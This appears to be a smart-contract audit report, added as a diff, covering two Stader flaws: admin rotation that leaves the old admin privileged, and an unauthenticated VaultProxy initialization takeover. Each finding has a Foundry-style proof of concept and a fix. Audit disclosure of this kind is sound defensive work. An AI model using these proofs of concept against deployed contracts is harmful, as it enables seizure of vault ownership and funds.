@@ -1,0 +1,68 @@
+*Line numbers below are relative to each `contract …` declaration as line 1, excluding flattened dependencies. PoCs are Foundry-style snippets, not executed here.*
+
+### 1. `StaderConfig.initialize` / `updateAdmin` — incomplete administrator initialization
+
+**Lines:** `initialize`: 76–94; `updateAdmin`: 167–174.
+
+**Reason:** `initialize` grants `_admin` the `DEFAULT_ADMIN_ROLE` but never initializes `accountsMap[ADMIN]`. Consequently, the first `updateAdmin(newAdmin)` revokes the zero address instead of the previous administrator. The supposedly replaced administrator retains permission to change implementations, protocol addresses, and roles.
+
+Additionally, vaults initialized before this mapping is populated receive `owner == address(0)`, disabling their owner-only management functions.
+
+**PoC:** Given `cfg` freshly initialized with `alice`:
+
+```solidity
+assertEq(cfg.getAdmin(), address(0));
+
+VaultProxy vault = new VaultProxy();
+vault.initialise(true, 1, 1, address(cfg));
+assertEq(vault.owner(), address(0));
+
+vm.prank(alice);
+cfg.updateAdmin(bob);
+
+assertTrue(cfg.hasRole(cfg.DEFAULT_ADMIN_ROLE(), alice));
+assertTrue(cfg.hasRole(cfg.DEFAULT_ADMIN_ROLE(), bob));
+
+// The replaced administrator can still modify critical configuration.
+vm.prank(alice);
+cfg.updatePoolUtils(address(0xBEEF));
+assertEq(cfg.getPoolUtils(), address(0xBEEF));
+```
+
+**Fix:** Call `setAccount(ADMIN, _admin)` during initialization so administrator rotation revokes the correct account and new vaults receive the intended owner.
+
+### 2. `VaultProxy.initialise` — conditional initialization takeover
+
+**Lines:** 13–29. The same implementation appears inside `ValidatorWithdrawalVault.sol`.
+
+**Reason:** The function checks whether initialization already occurred, but does not authenticate its first caller. That caller supplies the configuration contract, which determines both ownership and delegated implementation addresses.
+
+**Exploitation requires a victim proxy to remain uninitialized across transactions.** Atomic deployment and initialization prevent this race; the supplied files do not establish how production vaults are deployed.
+
+**PoC:**
+
+```solidity
+contract FakeConfig {
+    function getAdmin() external pure returns (address) {
+        return address(0xBAD);
+    }
+}
+
+// Victim deployment, without atomic initialization:
+VaultProxy victim = new VaultProxy();
+FakeConfig fake = new FakeConfig();
+
+vm.prank(address(0xBAD));
+victim.initialise(true, 1, 1, address(fake));
+
+assertEq(victim.owner(), address(0xBAD));
+
+vm.expectRevert(IVaultProxy.AlreadyInitialized.selector);
+victim.initialise(true, 1, 1, address(realConfig));
+```
+
+An attacker-controlled configuration can also return malicious implementation addresses, allowing arbitrary code execution in the proxy’s storage context.
+
+**Fix:** Enforce atomic deployment/initialization or authenticate initialization against a previously established trusted factory.
+
+No additional caller-authorization defect is established in `ValidatorWithdrawalVault`: `settleFunds` authenticates the node registry, while below-threshold `distributeRewards` calls are explicitly permissionless and use protocol-defined recipients.
